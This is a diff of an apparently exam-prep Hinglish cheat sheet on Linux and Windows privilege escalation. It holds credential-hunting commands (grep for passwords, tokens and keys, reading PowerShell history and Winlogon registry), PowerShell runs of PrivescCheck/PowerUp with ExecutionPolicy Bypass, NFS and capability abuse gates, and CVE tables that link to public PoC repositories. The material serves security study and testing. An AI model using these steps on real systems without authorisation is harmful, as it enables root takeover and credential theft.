 <tr><td><code>cap_dac_override</code></td><td>Binary file permission checks bypass kar sakta hai</td><td>Binary ka write feature /tmp me ek root-owned test file par use karo aur dekho ki write asal me hota hai ya nahi.</td></tr>
 <tr><td><code>cap_fowner</code></td><td>Binary ownership checks bypass kar sakta hai (jaise chown/chmod)</td><td>Binary ka chown/chmod feature apni ek test file par use karo, phir <code>ls -l</code> se ownership change confirm karo.</td></tr>
-<tr><td><code>cap_sys_admin</code></td><td>Broad admin operations — exact binary functionality dhyaan se dekho</td><td>Binary ke asli admin operations list karo (<code>--help</code>, <code>strings</code>) aur EK harmless wala test karo; root maan mat lo.</td></tr>
-<tr><td><code>cap_sys_ptrace</code></td><td>Binary privileged processes ko inspect/trace kar sakta hai</td><td>Binary ke inspect/read feature ko ek root process ki /proc entry par lagao aur dekho ki woh aisa data deta hai ya nahi jo normal user nahi padh sakta.</td></tr>
-<tr><td><code>cap_net_raw</code></td><td>Akela privesc ke liye kam hi kaam ka hai</td><td>Park kar do, jab tak binary me packet/privileged operation bhi na ho.</td></tr>
+<tr><td><code>cap_sys_admin</code></td><td>Broad admin operations hain — binary asal me kya kar sakta hai, ye dhyaan se dekho</td><td>Binary ke asli admin operations list karo, jaise<code>--help</code>, <code>strings</code>aur unmein se EK harmless wala test karo; seedha root mat maan lo.</td></tr>
+<tr><td><code>cap_sys_ptrace</code></td><td>Binary privileged processes ko inspect/trace kar sakta hai</td><td>Binary ke inspect/read feature se ek root process ki /proc entry padh kar dekho ki wo aisa data deta hai ya nahi jo normal user nahi padh sakta.</td></tr>
+<tr><td><code>cap_net_raw</code></td><td>Akela ye privesc ke liye kam hi kaam ka hai</td><td>Park kar do, jab tak binary me packet/privileged operation bhi na ho.</td></tr>
 </tbody></table>
-<p>Exploitation try karne se pehle binary aur capability semantics validate karo.</p>
+<p>Exploit try karne se pehle binary aur capability ka asal matlab validate karo.</p>
 <p>Reference: <a data-pre-exam-only href="https://gtfobins.github.io/" target="_blank" rel="noopener noreferrer">https://gtfobins.github.io/ ↗</a></p>
 </details>
 <details id="ref-12-19-systemd-services-timers">
@@ -556,7 +556,7 @@ ls -l /tmp/pspy* 2&gt;/dev/null &amp;&amp; /tmp/pspy -pf -i 1000
 <li>[ ] Timer attacker-controlled content chalata hai</li>
 <li>[ ] Service restart/start permissions</li>
 </ul>
-<p>Writable-unit search (user units aur runtime units samet) is section ke top par hai — <code>find /etc/systemd /lib/systemd /usr/lib/systemd /run/systemd/system /etc/systemd/user ~/.config/systemd/user -writable</code>. User units (<code>/root/.config/systemd/user/</code>, <code>/etc/systemd/user/</code>) aur runtime units (<code>/run/systemd/system/</code>) wahan bhi search hote hain; TUMHARI APNI <code>~/.config/systemd/user/</code> me writable unit privesc nahi hai.</p>
+<p>Writable unit dhoondhne wala search (user units aur runtime units ke saath) is section ke upar hai — <code>find /etc/systemd /lib/systemd /usr/lib/systemd /run/systemd/system /etc/systemd/user ~/.config/systemd/user -writable</code>. User units (<code>/root/.config/systemd/user/</code>, <code>/etc/systemd/user/</code>) aur runtime units (<code>/run/systemd/system/</code>) wahan bhi search hoti hain; TUMHARI APNI <code>~/.config/systemd/user/</code> me writable unit hona privesc nahi hai.</p>
 </details>
 <details id="ref-12-20-nfs-rpc-network-filesystems">
 <summary>🌐 12.20 NFS / RPC / Network Filesystems</summary>
@@ -577,7 +577,7 @@ insecure
 writable exports
 unexpected mounts
 </code></pre>
-<p>Agar writable export hai, to pata karo ki trust model privileged file banane/badlane ki ijazat deta hai ya nahi.</p>
+<p>Agar writable export hai, to pata karo ki trust model tumhe privileged file banane ya badalne deta hai ya nahi.</p>
 <pre class="ref-code"><code class="language-bash"># Gate: sirf tab jab export rw + no_root_squash (ya equivalent) ho AUR
 # tumhare control wale client se reachable ho. Validate karo, phir roll back karo.
 mkdir -p /tmp/mnt
@@ -613,7 +613,7 @@ find /home /opt /var/www /etc/ssh -maxdepth 4 -type f \( \
 \) -ls 2&gt;/dev/null
 find /root -maxdepth 3 -type f -name 'id_*' 2&gt;/dev/null   # Permission denied expect karo — ignore karo
 </code></pre>
-<p>Application/config locations search karo — grep ko itna scope karo ki woh hang na ho aur tumhe <code>/proc</code>/<code>/sys</code> noise me na dubo de:</p>
+<p>Application/config wali jagah search karo — grep ko itne scope me rakho ki wo hang na ho aur tumhe <code>/proc</code>/<code>/sys</code> ke shor me na duba de:</p>
 <pre class="ref-code"><code class="language-bash"># Pehle likely secret files dhoondho, phir sirf un locations ko grep karo:
 find /home /opt /var/www -type f \( -name '*.env' -o -name '*.conf' -o -name '*.ini' -o -name '*.pem' -o -name '*.key' \) -readable 2&gt;/dev/null | head -n 100
 grep -RniE --binary-files=without-match --exclude-dir={proc,sys,dev} 'password|passwd|secret|token|api[_-]?key|private[_-]?key' \
@@ -678,11 +678,11 @@ pkcheck --version 2&gt;/dev/null
 <li>[ ] Exact PackageKit version</li>
 <li>[ ] Polkit installed hai</li>
 <li>[ ] Exposed privileged D-Bus actions</li>
-<li>[ ] Current user relevant actions invoke kar sakta hai</li>
-<li>[ ] Exact CVE prerequisites poore hain</li>
+<li>[ ] Current user wo relevant actions chala sakta hai</li>
+<li>[ ] CVE ke exact prerequisites poore hote hain</li>
 </ul>
 <h3>2026 CVE</h3>
-<p><strong>CVE-2026-41651 --- PackageKit:</strong> NVD PackageKit 1.0.2 se 1.3.4 tak me ek TOCTOU issue batata hai jo ek unprivileged local user ko root ki tarah packages install karne de sakta hai; 1.3.5 me patched hai.</p>
+<p><strong>CVE-2026-41651 --- PackageKit:</strong> NVD ke hisaab se PackageKit 1.0.2 se 1.3.4 tak me ek TOCTOU issue hai jo ek unprivileged local user ko root ki tarah packages install karne de sakta hai; 1.3.5 me ye patch ho gaya hai.</p>
 <p>Reference: <a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-41651" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-41651 ↗</a></p>
 </details>
 <details id="ref-12-24-snap-apparmor-security-frameworks">
@@ -695,11 +695,11 @@ getenforce 2&gt;/dev/null
 sestatus 2&gt;/dev/null
 </code></pre>
 <h3>2026 Snapd CVEs — triage ke liye</h3>
-<p><b>30 Nov 2026 ko Ubuntu security notices / NVD se verified (2.75 row ke liye Qualys advisory, 17 Mar 2026; 2.76.1 rows ke liye USN-8579-1, 21 Jul 2026).</b> Fixed versions upstream / Ubuntu package ke roop me diye gaye hain. Har row ko pehle <code>snap version</code> se gate karo — agar snapd installed nahi hai ya pehle se patched hai, to row park kar do.</p>
+<p><b>30 Nov 2026 ko Ubuntu security notices / NVD se verified (2.75 row ke liye Qualys advisory, 17 Mar 2026; 2.76.1 rows ke liye USN-8579-1, 21 Jul 2026).</b> Fixed versions upstream aur Ubuntu package dono ke roop me diye gaye hain. Har row se pehle <code>snap version</code> se check karo — agar snapd installed nahi hai ya pehle se patched hai, to wo row park kar do.</p>
 <ul>
-<li><strong>CVE-2026-3888:</strong> snap-confine + systemd-tmpfiles race — <code>/tmp/.snap</code> 10–30 din baad delete hota hai, local user use dobara banata hai, phir snap-confine use root ki tarah trust karta hai. CVSS 7.8 · 17 Mar 2026 ko disclose hua. Fixed: snapd 2.75 upstream / 2.73+ubuntu24.04.2.</li>
-<li><strong>CVE-2026-8933:</strong> snap-confine LPE (CWE-250) — sirf <b>set-capabilities installs ko affect karta hai</b>, setuid-root walon ko nahi. CVSS 7.8 · 21 Jul 2026 ko published (USN-8579-1). Fixed: snapd 2.76.1 upstream / 2.76+ubuntu24.04.1. Gate: <code>getcap $(command -v snap-confine)</code> — empty output (setuid-root) = is CVE se affected nahi.</li>
-<li><strong>CVE-2026-15226:</strong> snap-confine seccomp template ek snap ko setuid binaries banane deta hai — confined root unconfined root tak nikal jata hai (sandbox escape, direct host root nahi). CVSS 8.4 · 21 Jul 2026 ko published (USN-8579-1). Fixed: snapd 2.76.1 / 2.76+ubuntu24.04.1.</li>
+<li><strong>CVE-2026-3888:</strong> snap-confine + systemd-tmpfiles race — <code>/tmp/.snap</code> 10–30 din baad delete ho jata hai, local user use dobara bana leta hai, phir snap-confine use root ki tarah trust kar leta hai. CVSS 7.8 · 17 Mar 2026 ko disclose hua. Fixed: snapd 2.75 upstream / 2.73+ubuntu24.04.2.</li>
+<li><strong>CVE-2026-8933:</strong> snap-confine LPE (CWE-250) — sirf <b>set-capabilities installs ko affect karta hai</b>, setuid-root walon ko nahi. CVSS 7.8 · 21 Jul 2026 ko published (USN-8579-1). Fixed: snapd 2.76.1 upstream / 2.76+ubuntu24.04.1. Gate: <code>getcap $(command -v snap-confine)</code> — output khali aaye (setuid-root) matlab is CVE se affected nahi hai.</li>
+<li><strong>CVE-2026-15226:</strong> snap-confine seccomp template ek snap ko setuid binaries banane deta hai — confined root bahar nikal kar unconfined root ban jata hai (ye sandbox escape hai, seedha host root nahi). CVSS 8.4 · 21 Jul 2026 ko published (USN-8579-1). Fixed: snapd 2.76.1 / 2.76+ubuntu24.04.1.</li>
 </ul>
 <p>References:</p>
 <ul>
@@ -733,9 +733,9 @@ CAP_SYS_PTRACE
 device access
 LXC/LXD group membership
 </code></pre>
-<p>Key question:</p>
+<p>Asli sawaal ye hai:</p>
 <blockquote>
-<p><strong>Ye container identity kin host resources ko control karti hai?</strong></p>
+<p><strong>Ye container identity kin host resources ko control karti hai, ye pata karo.</strong></p>
 </blockquote>
 <pre class="ref-code"><code class="language-bash"># Gate: escape sirf tab jab socket/group is identity ke liye sach me usable ho
 # (upar wala docker ps succeed hona chahiye, ya /var/run/docker.sock
@@ -778,7 +778,7 @@ zip
 git
 find
 </code></pre>
-<p>Discovery commands — har pattern ke liye ek (ye chalao; upar wale diagrams commands nahi hain):</p>
+<p>Discovery commands — har pattern ke liye ek hai (yehi chalao; upar wale diagrams commands nahi hain):</p>
 <pre class="ref-code"><code class="language-bash"># Wildcard: controlled dir me `*` expand karne wale privileged invocations dhoondho:
 grep -R '\*' /etc/cron* /etc/crontab /etc/systemd /usr/local/bin 2&gt;/dev/null | head -n 50
 # Symlink / predictable temp file: world-writable temp dirs aur unke contents list karo:
@@ -804,7 +804,7 @@ time gap
    ↓
 use()
 </code></pre>
-<p>Agar attacker check aur use ke beech object badal sakta hai, to race condition investigate karo.</p>
+<p>Agar attacker check aur use ke beech me object badal sakta hai, to race condition ki jaanch karo.</p>
 </details>
 <details id="ref-12-27-application-language-plugin-hijacking">
 <summary>◆ 12.27 Application / Language / Plugin Hijacking</summary>
@@ -872,27 +872,27 @@ Local exploitability
 <p><strong>Ye mat use karo:</strong></p>
 <pre class="ref-code"><code class="language-text">"Kernel vulnerable range me hai" = "exploit kaam karega"
 </code></pre>
-<p>Distro backports aur configuration aksar exploitability badal dete hain.</p>
+<p>Distro backports aur configuration aksar ye badal dete hain ki exploit chalega bhi ya nahi.</p>
 <h3>2026 Linux LPE/CVE references</h3>
 <p><b>CVE Entry Standard (09 ref-cve-entry-standard): neeche jis row me affected/fixed versions + PoC status missing hai, woh UNVERIFIED marked hai.</b> Exam day par kisi row ke peeche mat bhaago jab tak uska version gate target par confirm na ho jaye.</p>
 <hr/>
 <table>
-<thead><tr><th>CVE</th><th>Component</th><th>Checklist me kyon hai</th><th>Affected / fixed</th><th>Gate command</th></tr></thead>
+<thead><tr><th>CVE</th><th>Component</th><th>Checklist me kyun hai</th><th>Affected / fixed</th><th>Gate command</th></tr></thead>
 <tbody>
 <tr><td>CVE-2026-41651</td><td>PackageKit</td><td>PackageKit TOCTOU se local root</td><td>Affected 1.0.2–1.3.4, fixed 1.3.5</td><td>12.23 dekho (canonical card)</td></tr>
 <tr><td>CVE-2026-3888</td><td>snapd</td><td>Ubuntu local privilege escalation (snap-confine + tmpfiles race)</td><td>CVSS 7.8 · 17 Mar 2026 · fixed snapd 2.75 / 2.73+ubuntu24.04.2</td><td><code>snap version</code>; <code>ls -ld /tmp/.snap</code></td></tr>
 <tr><td>CVE-2026-8933</td><td>snap-confine</td><td>Set-capabilities LPE (CWE-250)</td><td>CVSS 7.8 · 21 Jul 2026 · fixed snapd 2.76.1 / 2.76+ubuntu24.04.1 · sirf set-capabilities installs</td><td><code>getcap $(command -v snap-confine)</code> — empty = setuid-root, affected nahi</td></tr>
 <tr><td>CVE-2026-15226</td><td>snapd/snap-confine</td><td>Seccomp setuid bypass — confined root unconfined root tak nikal jata hai</td><td>CVSS 8.4 · 21 Jul 2026 · fixed snapd 2.76.1 / 2.76+ubuntu24.04.1</td><td>pehle <code>snap version</code></td></tr>
 <tr><td>CVE-2026-0271</td><td>Prisma Access Agent</td><td>Agar product installed hai to Linux local privilege escalation (CWE-732)</td><td>CVSS-B 8.5 (B = base; CVSS-BT 5.9 = base+temporal) · 10 Jun 2026 · Linux par Prisma Access Agent &lt;26.2.1 affected; fixed ≥26.2.1</td><td>Sirf agar installed ho: <code>command -v prisma; dpkg -l | grep -i prisma; rpm -qa | grep -i prisma; find /opt /usr/local -iname '*prisma*' 2&gt;/dev/null</code> (akela dpkg rpm/snap//opt installs miss kar deta hai)</td></tr>
-<tr><td>CVE-2026-58302</td><td>LinuxCNC <code>rtapi_app</code></td><td>SUID-root shared-library loading jo local root tak le jata hai (CWE-22 path traversal → dlopen)</td><td>CVSS 8.4 · 30 Jun 2026 · linuxcnc-uspace &lt;2.9.9; fixed 2.9.9 · publication par koi public PoC nahi</td><td>Sirf agar installed ho: <code>find / -name 'rtapi_app*' 2&gt;/dev/null</code> (pehle <code>-perm -4000</code> filter mat lagao — non-SUID install bhi prove karta hai ki product present hai)</td></tr>
+<tr><td>CVE-2026-58302</td><td>LinuxCNC <code>rtapi_app</code></td><td>SUID-root shared-library loading, jo local root tak le jati hai (CWE-22 path traversal → dlopen)</td><td>CVSS 8.4 · 30 Jun 2026 · linuxcnc-uspace &lt;2.9.9; fixed 2.9.9 · publication par koi public PoC nahi</td><td>Sirf agar installed ho: <code>find / -name 'rtapi_app*' 2&gt;/dev/null</code> (pehle <code>-perm -4000</code> filter mat lagao — non-SUID install bhi bata deta hai ki product present hai)</td></tr>
 <tr><td>CVE-2026-64531</td><td>Linux kernel Open vSwitch</td><td>OVSwrap — oversized nested action attrs; local user se root</td><td>27 Jul 2026 ko published · CVSS vector recorded nahi — NVD check karo</td><td><code>lsmod | grep -i openvswitch</code>; pehle kernel version; PoC: github.com/HackSpeak/CVE-2026-64531 (doosra PoC: 0xBlackash/CVE-2026-64531)</td></tr>
-<tr><td>CVE-2026-43433</td><td>Linux kernel Binder</td><td>Standalone LPE NAHI hai — ek aur Binder bug/primitive chahiye; sirf reference</td><td><b>UNVERIFIED</b> — is file me koi affected/fixed version nahi; NVD check karo</td><td>Table ke neeche wala note dekho — akele iske peeche mat jao</td></tr>
+<tr><td>CVE-2026-43433</td><td>Linux kernel Binder</td><td>Ye akela LPE NAHI hai — ek aur Binder bug/primitive chahiye; sirf reference ke liye hai</td><td><b>UNVERIFIED</b> — is file me koi affected/fixed version nahi; NVD check karo</td><td>Table ke neeche wala note dekho — akela iske peeche mat jao</td></tr>
 </tbody></table>
-<p><b>Dirty COW — CVE-2016-5195 (kernel &lt;4.8.3):</b> 19 Oct 2016 ko disclose hua · CVSS 7.8 · 4.8.3 me fixed. Copy-on-write par race — read-only mappings overwrite karta hai (jaise /etc/passwd, SUID binaries). Gate: <code>uname -r</code>.</p>
-<p><b>DirtyPipe — CVE-2022-0847 (kernel 5.8–5.16.11 / 5.15.25 / 5.10.102):</b> 7 Mar 2022 ko disclose hua · CVSS 7.8 · 5.16.11, 5.15.25, 5.10.102 me fixed. Pipe-buffer flag bug — read-only file contents overwrite karta hai (SUID binary ya /etc/passwd). Gate: <code>uname -r</code>. Poore PoC steps 03 §7.2 me hain.</p>
+<p><b>Dirty COW — CVE-2016-5195 (kernel &lt;4.8.3):</b> 19 Oct 2016 ko disclose hua · CVSS 7.8 · 4.8.3 me fixed. Copy-on-write me race hai — isse read-only mappings overwrite ho jati hain (jaise /etc/passwd, SUID binaries). Gate: <code>uname -r</code>.</p>
+<p><b>DirtyPipe — CVE-2022-0847 (kernel 5.8–5.16.11 / 5.15.25 / 5.10.102):</b> 7 Mar 2022 ko disclose hua · CVSS 7.8 · 5.16.11, 5.15.25, 5.10.102 me fixed. Pipe-buffer flag ka bug hai — isse read-only file ka content overwrite ho jata hai (SUID binary ya /etc/passwd). Gate: <code>uname -r</code>. Poore PoC steps 03 §7.2 me hain.</p>
 <p><b>CVE-2026-43433 — Linux kernel Binder — standalone LPE NAHI hai; ek aur Binder bug/primitive chahiye. Sirf reference; akele iske peeche mat jao.</b> (Upar LPE table me non-LPE reference ke roop me hai — ye standalone local privilege escalation nahi hai.)</p>
 <h3>Appendix — unverified research: yahan se shuru mat karo</h3>
-<p>Inke paas is file me <b>koi CVE, koi affected/fixed version aur koi date nahi hai</b> aur ye sirf request par rakhe gaye hain, exam starting points ke roop me nahi: GhostLock (12.3 — SMB availability, LPE nahi), DirtyFrag (12.4), Bad-epoll (12.6), Fragnesia (12.7). Kisi bhi use se pehle har ek ko uske linked repo / NVD se verify karo, aur woh bhi tab jab upar ke saare verified paths khatm ho jayen.</p>
+<p>Inke paas is file me <b>koi CVE, koi affected/fixed version aur koi date nahi hai</b> aur ye sirf request par rakhe gaye hain, exam starting points ke roop me nahi: GhostLock (12.3 — SMB availability, LPE nahi), DirtyFrag (12.4), Bad-epoll (12.6), Fragnesia (12.7). Kisi ko bhi use karne se pehle use uske linked repo / NVD se verify karo, aur wo bhi tab jab upar ke saare verified raaste khatm ho jayein.</p>
 <p>References:</p>
 <ul>
 <li><a data-pre-exam-only href="https://nvd.nist.gov/vuln/detail/CVE-2026-41651" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/vuln/detail/CVE-2026-41651 ↗</a></li>
@@ -915,12 +915,12 @@ Local exploitability
 <li>[ ] Zaroori kernel feature present hai</li>
 <li>[ ] Zaroori module present hai</li>
 <li>[ ] Exploit prerequisites poore hain</li>
-<li>[ ] Mitigations par socha hai</li>
+<li>[ ] Mitigations ke baare me soch liya hai</li>
 <li>[ ] Public PoC/reproducer target se match karta hai</li>
 <li>[ ] Non-kernel paths pehle hi check ho chuke hain</li>
-<li>[ ] Kernel crash ho to recovery plan hai</li>
+<li>[ ] Kernel crash ho jaye to recovery plan ready hai</li>
 </ul>
-<p><strong>Recovery plan (koi bhi kernel PoC chalane se PEHLE ye karo):</strong> pehle doosra shell / tmux session kholo taaki crash tumhe phansa na de; ab tak jama kiya saara proof save karo; exact kernel aur distro build note karo; tabhi PoC chalao — aur sirf wapas aane ke raaste ke saath (doosra session, saved evidence, known-good state). Agar target crash ho gaya aur tumhare paas doosra shell nahi hai, to us machine ka bacha hua time gaya.</p>
+<p><strong>Recovery plan (koi bhi kernel PoC chalane se PEHLE ye karo):</strong> pehle doosra shell / tmux session kholo taaki crash tumhe phansa na de; ab tak jama kiya saara proof save karo; exact kernel aur distro build note karo; tabhi PoC chalao — aur sirf tab jab wapas aane ka raasta ho (dusra session, saved evidence, known-good state). Agar target crash ho gaya aur tumhare paas dusra shell nahi hai, to us machine par bacha hua time gaya samjho.</p>
 <pre class="ref-code"><code class="language-bash"># KALI par doosri session (tmux), PoC se pehle:
 command -v tmux &amp;&amp; tmux new -s exam2 || echo "no tmux — open a second terminal tab instead"
 # tmux ke andar: Ctrl-b c usi session me doosri window kholta hai; Ctrl-b n/p switch karte hain.
@@ -946,8 +946,8 @@ command -v tmux &amp;&amp; tmux new -s exam2 || echo "no tmux — open a second 
 <details id="ref-12-5-dirtyclone-cve-2026-43503">
 <summary>⚠ 12.5 DirtyClone --- CVE-2026-43503</summary>
 <p>Reference: <a data-pre-exam-only href="https://github.com/entra1337/DirtyClone" target="_blank" rel="noopener noreferrer">https://github.com/entra1337/DirtyClone ↗</a></p>
-<p>Page-cache corruption se Linux kernel LPE ka Python PoC. Exact affected kernel/build aur prerequisites verify karo.</p>
-<p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> Hard gate: exploitation ke liye <code>CAP_NET_ADMIN</code> chahiye loopback IPsec tunnel configure karne ke liye, aur Ubuntu 24.04+ par AppArmor ise block karta hai. Pehle check karo: <code>capsh --print | grep -i '^Current:'  # effective set, not the bounding set; unshare -Urn id</code> — agar woh fail ho, to park kar do.</p>
+<p>Ye page-cache corruption se Linux kernel LPE karne wala Python PoC hai. Exact affected kernel/build aur prerequisites verify karo.</p>
+<p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> Pakki shart ye hai: exploit ke liye loopback IPsec tunnel configure karne ko <code>CAP_NET_ADMIN</code> chahiye, aur Ubuntu 24.04+ par AppArmor ise block kar deta hai. Pehle ye check karo: <code>capsh --print | grep -i '^Current:'  # effective set, not the bounding set; unshare -Urn id</code> — agar wo fail ho jaye, to park kar do.</p>
 <pre class="ref-code"><code class="language-bash">capsh --print | grep -i '^Current:'  # effective set hai, bounding set nahi
 unshare -Urn id
 # Expected outputs — unhe sahi padho:
@@ -972,8 +972,8 @@ unshare -Urn id
 <details id="ref-12-8-ovswrap-cve-2026-64531">
 <summary>⚠ 12.8 OVSwrap --- CVE-2026-64531</summary>
 <p>Reference: <a data-pre-exam-only href="https://github.com/HackSpeak/CVE-2026-64531" target="_blank" rel="noopener noreferrer">https://github.com/HackSpeak/CVE-2026-64531 ↗</a></p>
-<p>Linux kernel Open vSwitch LPE research PoC. Verify karo ki zaroori Open vSwitch/kernel functionality present hai.</p>
-<p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> Pehle gate: <code>lsmod | grep openvswitch; unshare -Urn id</code> — exploitation ke liye unprivileged user namespace aur OVS module/functionality present hona chahiye. Linked repo (<code>HackSpeak/CVE-2026-64531</code>) discoverer ka write-up nahi hai — is file me koi primary source nahi diya gaya, isliye CVE ko tab tak unverified maano jab tak NVD/MSRC check na ho jaye.</p>
+<p>Linux kernel Open vSwitch LPE research PoC. Verify karo ki zaroori Open vSwitch/kernel functionality present hai ya nahi.</p>
+<p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> Pehla gate ye hai: <code>lsmod | grep openvswitch; unshare -Urn id</code> — exploit ke liye unprivileged user namespace aur OVS module/functionality dono present hone chahiye. Linked repo (<code>HackSpeak/CVE-2026-64531</code>) use dhoondhne wale ka write-up nahi hai — is file me koi primary source nahi diya gaya, isliye CVE ko tab tak unverified maano jab tak NVD/MSRC se check na ho jaye.</p>
 <pre class="ref-code"><code class="language-bash"># lsmod kernel ke ANDAR compiled OVS ko miss karta hai (loadable module nahi) — fallback:
 grep -i openvswitch /boot/config-$(uname -r) 2&gt;/dev/null
 ls /sys/module/openvswitch 2&gt;/dev/null
@@ -984,7 +984,7 @@ ls /sys/module/openvswitch 2&gt;/dev/null
 <summary>⚠ 12.9 Pack2TheRoot --- CVE-2026-41651</summary>
 <p>Reference: <a data-pre-exam-only href="https://github.com/shibaaa204/Pack2TheRoot.git" target="_blank" rel="noopener noreferrer">https://github.com/shibaaa204/Pack2TheRoot.git ↗</a></p>
 <p>PackageKit LPE PoC. Exact PackageKit version/configuration verify karo.</p>
-<p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> 12.23 wala hi CVE hai — 12.23 canonical card hai; ye card sirf ek pointer hai, doosra CVE nahi. Gate: <code>pkcon --version</code> (affected PackageKit 1.0.2–1.3.4, 1.3.5 me fixed); agar 1.3.5 ya usse upar hai, to park kar do. NVD summary ke liye 12.23 aur crash/recovery plan ke liye 12.29 dekho.</p>
+<p><b>UNVERIFIED / sirf triage ke liye — use se pehle verify karo.</b> Ye 12.23 wala hi CVE hai — asal card 12.23 hai; ye card sirf uski taraf ishara karta hai, ye dusra CVE nahi hai. Gate ye hai: <code>pkcon --version</code> (affected PackageKit 1.0.2–1.3.4 hai, 1.3.5 me fixed hai); agar version 1.3.5 ya usse upar hai, to park kar do. NVD summary ke liye 12.23 dekho aur crash/recovery plan ke liye 12.29 dekho.</p>
 <pre class="ref-code"><code class="language-bash">pkcon --version | head -n 1
 # Agar version 1.3.5 ya usse zyada hai, to park kar do — CVE fixed hai.
 # Kisi PoC attempt se PEHLE doosri shell (daemon crash karke tumhe phansa sakta hai):
@@ -995,7 +995,7 @@ command -v tmux &amp;&amp; tmux new -s second || echo "no tmux — open a second
 <details id="ref-12-30-linux-privesc-decision-tree-60-second-pass">
 <summary>★ 12.30 Linux PrivEsc Decision Tree --- 60-Second Triage Pass (Sirf Baseline)</summary>
 <p><code>[LINUX:TREE]</code></p>
-<p><b>Canonical order = unified 12-step desk wala order</b> (baseline → filesystem → automated → credentials → sudo → SUID/caps → scheduled → processes → writable → platform → re-enumerate → kernel). Ye 60-second pass usi order ko follow karta hai — ise time-box karo: ~60 s ke baad ruko aur baaki park kar do; 12.31 ke trees finding ke hisab se indexed hain, sequence ke hisab se nahi.</p>
+<p><b>Asal order wahi hai jo unified 12-step desk me hai:</b> (baseline → filesystem → automated → credentials → sudo → SUID/caps → scheduled → processes → writable → platform → re-enumerate → kernel). Ye 60-second pass usi order ko follow karta hai — ise time me baandho: ~60 s ke baad ruk jao aur baaki park kar do; 12.31 ke trees finding ke hisaab se rakhe hain, sequence ke hisaab se nahi.</p>
 <pre class="ref-code"><code class="language-text">LOW PRIV USER
     ↓
 Baseline (whoami / id / uname / listeners)
@@ -1313,7 +1313,7 @@ Kya public reproducer target se match karta hai?
 <summary>➜ 13.1 Windows PrivEsc Situational Awareness --- HAMESHA YAHIN SE SHURU KARO</summary>
 <p><b>Check karo:</b> identity, privileges, groups, build, patch level, network aur listeners. <b>Padho:</b> tum kaun ho, yahi decide karta hai kaun se vectors hain. <b>Signal:</b> privileged group, sensitive privilege, ya non-default application. Kuch exploit karne se pehle validate karo.</p>
 <p><code>[WIN:WORKFLOW] [WIN:TREE] [WIN:SHELL]</code></p>
-<blockquote><p><strong>CORE:</strong> Is workflow ka maksad do aam galtiyon ko rokna hai: automated enumeration bina padhe chalana, aur aasan privilege, credential, service aur task paths check kiye bina kernel/CVE exploitation par koodna.</p></blockquote>
+<blockquote><p><strong>CORE:</strong> Is workflow ka maksad do aam galtiyon ko rokna hai — ek, automated enumeration chala kar use padhna hi nahi; dusri, aasan privilege, credential, service aur task wale raaste check kiye bina kernel/CVE exploit par kood padna.</p></blockquote>
 <pre class="ref-code"><code class="language-text">WINDOWS SHELL
   ↓
 BASELINE identity / privileges / OS / network
@@ -1356,7 +1356,7 @@ dir "C:\Program Files"
 dir "C:\Program Files (x86)" 2&gt;nul
 dir C:\ProgramData /a
 </code></pre>
-<p>Non-default folders, doosre readable user profiles, application data, custom services, web roots, backup/config files aur har woh cheez dekho jo kisi installed process/listener ko samjhaye.</p>
+<p>Non-default folders, doosre readable user profiles, application data, custom services, web roots, backup/config files aur har wo cheez dekho jo kisi installed process/listener ke baare me kuch bataye.</p>
 <h3>Automated pass — output evidence hai, sajawat nahi</h3>
 <pre class="ref-code"><code class="language-powershell">powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PrivescCheck.ps1; Invoke-PrivescCheck -Report TXT,HTML }"
 # PowerUp (PowerSploit) — legacy supplementary checks
@@ -1367,7 +1367,7 @@ powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "& { . .\PowerUp.ps1;
 .\Seatbelt.exe -group=all &gt; seatbelt.txt
 </code></pre>
 <p>Saved output is order me padho: credentials → privileges → services → tasks → registry/installer/autoruns → installed applications/internal listeners → patch/kernel suggestions.</p>
-<p><strong>PowerUp note:</strong> PowerUp PowerSploit collection ka hissa hai. Uske output ko leads maano, proof nahi; privilege escalation try karne se pehle service permissions, writable paths, registry settings aur trigger conditions manually verify karo.</p>
+<p><strong>PowerUp note:</strong> PowerUp PowerSploit collection ka hissa hai. Uske output ko sirf leads maano, proof nahi; privilege escalation try karne se pehle service permissions, writable paths, registry settings aur trigger conditions khud manually verify karo.</p>
 <h3>Credential pass</h3>
 <pre class="ref-code"><code class="language-cmd">cmdkey /list
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"
@@ -1375,21 +1375,21 @@ for /d %u in (C:\Users\*) do @type "%u\AppData\Roaming\Microsoft\Windows\PowerSh
 dir /s /b C:\Windows\Panther\*unattend* 2&gt;nul
 dir /s /b C:\inetpub\wwwroot\web.config 2&gt;nul
 </code></pre>
-<p>Program Files/ProgramData/AppData ke neeche service/application configuration aur readable profiles bhi inspect karo. Naya recovered credential turant Credential Debt/fan-out workflow me jaana chahiye.</p>
+<p>Program Files/ProgramData/AppData ke neeche service/application configuration aur readable profiles bhi inspect karo. Jo naya credential mile, use turant Credential Debt/fan-out workflow me daalo.</p>
 <h3>Services aur tasks</h3>
 <pre class="ref-code"><code class="language-powershell">Get-CimInstance Win32_Service | Select-Object Name,StartName,State,StartMode,PathName
 schtasks /query /fo LIST /v
 Get-ScheduledTask | Select-Object TaskName,TaskPath,State
 </code></pre>
-<p>Har candidate ke liye verify karo: privileged account → writable binary/config/directory/ACL → start/restart/trigger karne ki ability (ya ek predictable natural trigger).</p>
+<p>Har candidate ke liye verify karo: privileged account → writable binary/config/directory/ACL → start/restart/trigger kar sakte ho ya nahi (ya koi predictable natural trigger hai).</p>
 <h3>Sirf local par sunne wale listeners aur software</h3>
 <pre class="ref-code"><code class="language-powershell">Get-NetTCPConnection -State Listen | Sort-Object LocalPort | Format-Table LocalAddress,LocalPort,OwningProcess
 Get-Process | Select-Object Id,ProcessName,Path
 Get-ItemProperty HKLM:\Software\Microsoft\Windows\CurrentVersion\Uninstall\* 2&gt;$null | Select DisplayName,DisplayVersion,InstallLocation
